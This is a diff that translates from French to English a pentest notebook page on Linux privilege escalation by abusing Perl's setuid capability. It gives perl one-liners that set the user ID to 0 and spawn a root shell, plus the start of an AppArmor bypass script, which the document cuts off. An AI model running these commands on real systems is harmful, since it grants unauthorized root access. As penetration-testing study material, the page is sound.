@@ -2,33 +2,33 @@
 icon: spinner
 ---
 
-# Capacités (Perl) - Élévation de privilèges Linux
+# Capabilities (Perl) - Linux Privilege Escalation
 
-### Exploitation des **capacités** sur Perl
+### Exploiting **capabilities** on Perl
 
 {% embed url="https://gtfobins.github.io/gtfobins/perl/#capabilities" %}
 
-Nous listons les **capabilities** disponibles :
+List available **capabilities**:
 
 ```bash
 getcap -r / 2>/dev/null
 ```
 
-Nous remarquons que `perl` dispose de permissions particulières.
+We note that `perl` has special permissions.
 
 <figure><img src="../../.gitbook/assets/image (705).png" alt=""><figcaption></figcaption></figure>
 
-**Exécution d'une commande en tant que root**
+**Execute a command as root**
 
 ```bash
 perl -e 'use POSIX qw(setuid); POSIX::setuid(0); exec "whoami";'
 ```
 
-Nous obtenons **root**.
+We get **root**.
 
 <figure><img src="../../.gitbook/assets/image (706).png" alt=""><figcaption></figcaption></figure>
 
-### contournement d'AppArmor
+### AppArmor Bypass
 
 ```bash
 perl -e 'use POSIX qw(setuid); POSIX::setuid(0); exec "/bin/bash -p";'
@@ -36,11 +36,11 @@ perl -e 'use POSIX qw(setuid); POSIX::setuid(0); exec "/bin/bash -p";'
 
 <figure><img src="../../.gitbook/assets/image (707).png" alt=""><figcaption></figcaption></figure>
 
-Un binaire `/usr/bin/perl` est restreint par **AppArmor**
+The `/usr/bin/perl` binary is restricted by **AppArmor**
 
 <figure><img src="../../.gitbook/assets/image (708).png" alt=""><figcaption></figcaption></figure>
 
-Nous exploitons un [bug ](https://bugs.launchpad.net/zope3/+bug/191143)connu d'AppArmor pour contourner la restriction en créant un script :
+Use a known [AppArmor bug](https://bugs.launchpad.net/zope3/+bug/191143) to bypass the restriction by creating a script:
 
 ```basic
 #!/usr/bin/perl
